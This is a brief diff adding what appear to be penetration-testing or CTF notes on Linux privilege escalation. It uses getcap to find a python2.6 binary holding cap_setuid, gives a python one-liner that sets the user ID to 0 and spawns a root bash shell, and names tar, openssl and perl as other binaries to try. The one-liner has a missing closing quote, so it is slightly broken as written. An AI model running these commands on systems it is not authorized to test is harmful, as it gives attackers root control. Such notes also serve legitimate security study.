@@ -1,0 +1,10 @@
+getcap -r / 2>/dev/null
+output :- /usr/bin/python2.6 = cap_setuid+ep (ep means permit everything)
+
+We can run the below command to escalate to root. 
+	/usr/bin/python2.6 -c 'import os; os.setuid(0); os.system("/bin/bash)'
+
+We can also check try to use the above command for below  
+	tar
+	openssl
+	perl
